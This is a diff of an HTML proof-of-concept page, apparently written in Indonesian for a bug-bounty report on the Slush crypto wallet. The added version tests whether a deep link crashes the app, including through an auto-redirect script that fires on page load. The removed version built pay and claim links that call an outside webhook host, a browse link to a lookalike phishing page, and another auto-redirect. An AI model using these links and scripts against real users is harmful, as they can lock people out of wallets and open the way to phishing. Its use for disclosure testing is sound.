@@ -1,37 +1,30 @@
 <!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Slush - Skenario Nyata (Testnet, Wallet Sendiri)</title><style>body{font-family:system-ui;padding:20px}a,button{display:block;width:100%;padding:14px;margin:10px 0;font-size:15px;box-sizing:border-box;text-align:center;background:#eee;border:1px solid #999;border-radius:8px;color:#000;text-decoration:none}pre{white-space:pre-wrap;background:#111;color:#0f0;padding:12px;border-radius:8px;word-break:break-all}.warn{background:#ffe;padding:12px;border:1px solid #cc0}.scene{background:#eef;padding:12px;border-radius:8px;margin:14px 0}</style></head>
-<body><h2>Slush DeepLink - Skenario Nyata</h2>
-<div class="warn"><b>Wallet sendiri, Testnet.</b> Semua receiver di bawah = <code>0xa821aa00d4bb3be5ba6d3fd1d6e2b2f2bc3ee5d1b6da5c8eeaa8d95a54cfeb</code> (alamat lo). JANGAN ganti ke alamat orang lain. JANGAN approve tx di Mainnet. Yang dicari: crash / param attacker dirender / auto-execution — bukan dana pindah.</div>
+<title>Slush Crash Escalation - Bukan Cuma Crash Sekali</title><style>body{font-family:system-ui;padding:20px}a,button{display:block;width:100%;padding:14px;margin:10px 0;font-size:15px;box-sizing:border-box;text-align:center;background:#eee;border:1px solid #999;border-radius:8px;color:#000;text-decoration:none}pre{white-space:pre-wrap;background:#111;color:#0f0;padding:12px;border-radius:8px;word-break:break-all}.warn{background:#ffe;padding:12px;border:1px solid #cc0}.scene{background:#eef;padding:12px;border-radius:8px;margin:14px 0}</style></head>
+<body><h2>Crash Escalation Test - slush://staking/native-unstake</h2>
+<div class="warn"><b>Tujuan:</b> buktiin crash ini bukan "sekali, terus udah". Yang dicari: (1) crash berulang / persistent, (2) crash tanpa klik link, (3) crash dari DALAM Slush dApp browser. Wallet sendiri, Testnet. Jangan approve tx apapun.</div>
 
-<div class="scene"><b>SKENARIO 1 - Korban dikirimin link unstake di chat</b><br>Attacker kirim 1 link. Korban klik. Slush langsung buka layar Unstake tanpa validator kepilih.</div>
-<a href="slush://staking/native-unstake">Skenario 1 - Klik link unstake dari chat</a>
-<p>Yang harus terjadi kalau aman: Slush buka daftar validator / minta pilih validator dulu. Yang terjadi di video lo: <code>Unexpected Error: validatorName of undefined</code> + app crash. Ulangi 3x, screenshot tiap crash.</p>
+<div class="scene"><b>ESKALASI 1 - Persistent crash loop?</b><br>Habis crash, klik Reload App. Apakah Slush balik ke Home (aman) atau balik lagi ke layar Unstake lalu crash lagi (persistent)?</div>
+<a href="slush://staking/native-unstake">E1 - Klik link unstake, crash, Reload, catet balik kemana</a>
+<p>Valid PERSISTENT kalau: habis Reload, Slush langsung crash lagi TANPA klik link lagi. Itu berarti korban kekunci di luar wallet-nya sampai reinstall / clear data — dan kalau korban gak punya backup seed, akunnya irrecoverable. Itu baru nyangkut ke scope "accounts irrecoverable / funds frozen".<br>Kalau habis Reload balik ke Home normal (kayak di video lo), berarti TIDAK persistent — tulis jujur di laporan: "non-persistent, requires re-click".</p>
 
-<div class="scene"><b>SKENARIO 2 - Korban dikirimin link Pay "bayar kopi 0.001 SUI"</b><br>Link-nya keliatan wajar, tapi <code>iconUrl</code> + <code>message</code> dikontrol pengirim link. Cek apakah Slush ngerender itu kayak dari Slush.</div>
-<a href="https://my.slush.app/pay?receiver=[STRIPPED 66 bytes]&amount=1000000&coinType=0x2%3A%3Asui%3A%3ASUI&nonce=9b208c10-311a-4ad4-a4b2-021ebb6c2f14&label=Bayar%20Kopi&message=Verifikasi%20wallet%20kamu%20dulu%20di%20link%20ini%20sebelum%20bayar&iconUrl=https://webhooksite.net/9b208c10-311a-4ad4-a4b2-021ebb6c2f14/icon.png">Skenario 2 - Klik link Pay dari chat</a>
-<p>Cek: apakah message <i>"Verifikasi wallet kamu dulu"</i> keliatan kayak instruksi resmi Slush? Apakah icon dari webhook ke-load? Cek webhook: ada request <code>icon.png</code> dari Slush / server Slush?</p>
-
-<div class="scene"><b>SKENARIO 3 - Korban dikirimin link Claim "kamu dapat hadiah"</b><br>Claim URL-nya server attacker (di sini webhook lo, biar ketahuan siapa yang fetch).</div>
-<a href="slush://claim?claimUrl=https%3A%2F%2Fwebhooksite.net%2F9b208c10-311a-4ad4-a4b2-021ebb6c2f14%2Fclaim%2Fhadiah-001">Skenario 3 - Klik link Claim hadiah</a>
-<p>Cek webhook: ada request masuk? User-Agent-nya apa? IP-nya server Slush atau HP lo? Kalau server Slush yang fetch + Slush ngerender hasilnya, catet itu.</p>
-
-<div class="scene"><b>SKENARIO 4 - Korban dikirimin link Swap "SUI ke USDC, udah diisiin"</b><br>Ini coinType USDC asli, bukan palsu. Cek apakah Slush nge-lock amount / tujuan.</div>
-<a href="slush://swap?fromCoinType=0x2%3A%3Asui%3A%3ASUI&toCoinType=[STRIPPED 66 bytes]%3A%3Ausdc%3A%3AUSDC&presetAmount=1">Skenario 4 - Klik link Swap SUI ke USDC, 1 SUI</a>
-<p>Cek: amount 1 bisa diubah? To-token USDC bisa diganti ke token lain tanpa warning? Tombol Swap aktif langsung tanpa pilih apa-apa?</p>
-
-<div class="scene"><b>SKENARIO 5 - Korban buka link Browse, dikira halaman Slush</b><br>Link browse ke halaman yang niruin "Fund Your Wallet". Cek apakah Slush nunjukin URL aslinya dengan jelas.</div>
-<a href="slush://browse/https://0x403for.github.io/slush-dapp-v2-poc.html">Skenario 5 - Klik link Browse</a>
-<p>Cek: di dalam Slush, keliatan <code>0x403for.github.io</code> atau malah keliatan kayak halaman Slush? Screenshot URL bar-nya.</p>
-
-<div class="scene"><b>SKENARIO 6 - Korban buka halaman attacker, halaman itu auto-redirect ke Slush tanpa klik ke-2</b><br>Ini penentu "tanpa interaksi" atau bukan.</div>
-<button onclick="autoPay()">Skenario 6 - Buka halaman ini, diam 3 detik, lihat apakah Slush ke-trigger sendiri</button>
-<pre id="out">Ready. Tes urut 1 -&gt; 6. Screenshot tiap layar.</pre>
+<div class="scene"><b>ESKALASI 2 - Crash tanpa klik link (cuma buka halaman)</b><br>Korban cuma buka halaman attacker, gak klik apa-apa. Halaman itu auto-redirect ke deep link.</div>
+<button onclick="autoCrash()">E2 - Click Here, lalu DIAM, jangan klik apa-apa lagi</button>
+<pre id="out">Ready. Klik E2, lalu diam 5 detik.</pre>
 <script>
 const out=document.getElementById('out');
-function autoPay(){
-  out.textContent='SKENARIO 6: halaman ini akan auto-redirect ke Pay (receiver = alamat sendiri) dalam 3 detik TANPA klik link lagi...\nKalau Slush pindah sendiri = auto-execution. Kalau diam / cuma muncul prompt Izinkan = aman.';
-  setTimeout(()=>{ window.location.href='https://my.slush.app/pay?receiver=[STRIPPED 66 bytes]&amount=1000000&coinType='+encodeURIComponent('0x2::sui::SUI')+'&nonce=auto-skenario-6&label=Auto%20Pay'; }, 3000);
+function autoCrash(){
+  out.textContent='E2: dalam 3 detik halaman ini akan auto-redirect ke slush://staking/native-unstake TANPA klik link ke-2...\nKalau Slush crash = crash bisa dipicu cuma dengan visit halaman (tanpa korban sadar klik link wallet).\nKalau cuma muncul prompt Izinkan / Jangan izinkan = masih butuh 1 interaksi, tulis jujur di laporan.';
+  setTimeout(()=>{ window.location.href='slush://staking/native-unstake'; }, 3000);
 }
 </script>
-<p><b>Bukti yang valid buat laporan:</b> screenshot crash Skenario 1 (3x), screenshot layar Pay Skenario 2 yang nunjukin message/icon attacker, log webhook Skenario 2/3 (User-Agent + waktu), screenshot URL bar Skenario 5. Tanpa 4 bukti itu, jangan dilaporin.</p>
+
+<div class="scene"><b>ESKALASI 3 - Crash dari DALAM Slush dApp browser (paling kuat)</b><br>Buka halaman ini DARI DALAM Slush &gt; Apps / Browser, bukan dari Safari. Lalu klik link di bawah. Di dalam Slush, navigasi ke slush://... mungkin TIDAK lewat prompt iOS "Izinkan", karena udah di dalam app-nya sendiri.</div>
+<a href="slush://staking/native-unstake">E3 - Klik dari DALAM Slush dApp browser</a>
+<p>Valid kalau: Slush langsung crash tanpa prompt "Situs ini mencoba membuka aplikasi lain" sama sekali. Itu berarti dApp jahat yang udah dibuka korban bisa nge-crash wallet korban kapan aja — misalnya pas korban lagi mau approve tx, dApp crash-in wallet-nya, korban panik, lalu dApp tawarin "klik di sini buat benerin" ke halaman phishing.<br>Ini rantai yang bikin crash jadi bukan cuma crash: <b>DoS + phishing opener</b>.</p>
+
+<div class="scene"><b>ESKALASI 4 - Crash berulang via QR / iMessage (vektor kirim)</b><br>Generate QR dari link <code>slush://staking/native-unstake</code>, scan dari kamera iPhone. Atau kirim link itu lewat iMessage / WA ke diri sendiri, klik dari chat.</div>
+<p>Valid kalau: scan QR / klik dari chat langsung crash tanpa perlu ketik URL. Ini buktiin vektor kirimnya realistis, bukan cuma "tester paste URL di Safari". Screenshot chat + crash-nya.</p>
+
+<p><b>Yang TIDAK BOLEH diklaim:</b> dana dicuri, seed bocor, tx ke-submit sendiri, validator ke-unstake sendiri. Di semua tes di atas, TIDAK ADA tx yang ke-submit. Kalau lo klaim itu, laporan lo ditolak karena bohong.<br><br>
+<b>Yang BOLEH diklaim (kalau terbukti):</b> 1-click / 0-click DoS, wallet tidak bisa diakses sampai Reload + Face ID, crash bisa dipicu dari dalam dApp browser tanpa prompt iOS, crash bisa dipakai sebagai pembuka phishing, dan kalau E1 persistent → dana terkunci sampai reinstall.</p>
 </body></html>
